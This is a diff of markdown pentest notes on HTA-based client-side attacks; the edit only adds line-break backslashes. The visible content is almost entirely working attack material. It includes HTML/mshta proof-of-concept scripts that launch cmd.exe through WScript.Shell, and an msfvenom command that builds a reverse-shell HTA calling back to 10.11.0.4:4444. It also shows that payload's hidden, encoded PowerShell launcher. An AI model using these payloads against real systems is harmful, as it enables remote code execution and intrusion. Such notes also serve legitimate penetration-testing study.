@@ -70,30 +70,30 @@
 
 - Simple proof-of-concept  
 
-`<html> `
-`<body> `
-`<script> `
-`var c= 'cmd.exe' `
-`new ActiveXObject('WScript.Shell').Run(c); `
-`</script> `
-`</body> `
+`<html> `\
+`<body> `\
+`<script> `\
+`var c= 'cmd.exe' `\
+`new ActiveXObject('WScript.Shell').Run(c); `\
+`</script> `\
+`</body> `\
 `</html> `
 
 
 mshta.exe 
 
-`<html> `
-`<head> `
-`<script> `
-`var c= 'cmd.exe' `
-`new ActiveXObject('WScript.Shell').Run(c); `
-`</script> `
-`</head> `
-`<body> `
-`<script> `
-`self.close(); `
-`</script> `
-`</body> `
+`<html> `\
+`<head> `\
+`<script> `\
+`var c= 'cmd.exe' `\
+`new ActiveXObject('WScript.Shell').Run(c); `\
+`</script> `\
+`</head> `\
+`<body> `\
+`<script> `\
+`self.close(); `\
+`</script> `\
+`</body> `\
 `</html> `
 
 
@@ -101,14 +101,14 @@ mshta.exe
 
 `sudo msfvenom -p windows/shell_reverse_tcp LHOST=10.11.0.4 LPORT=4444 -f hta-psh -o /var/www/html/evil.hta `
 
-`sudo cat /var/www/html/evil.hta `
-`<script language="VBScript"> `
-`window.moveTo -4000, -4000 `
-`Set iKqr8BWFyuiK = CreateObject("Wscript.Shell") `
-`Set t6tI2tnp = CreateObject("Scripting.FileSystemObject") `
-`For each path in Split(iKqr8BWFyuiK.ExpandEnvironmentStrings("%PSModulePath%"),";") `
-`If t6tI2tnp.FileExists(path + "\..\powershell.exe") Then `
-`iKqr8BWFyuiK.Run "powershell.exe -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcg... `
+`sudo cat /var/www/html/evil.hta `\
+`<script language="VBScript"> `\
+`window.moveTo -4000, -4000 `\
+`Set iKqr8BWFyuiK = CreateObject("Wscript.Shell") `\
+`Set t6tI2tnp = CreateObject("Scripting.FileSystemObject") `\
+`For each path in Split(iKqr8BWFyuiK.ExpandEnvironmentStrings("%PSModulePath%"),";") `\
+`If t6tI2tnp.FileExists(path + "\..\powershell.exe") Then `\
+`iKqr8BWFyuiK.Run "powershell.exe -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcg... `\
 `... `
 
 
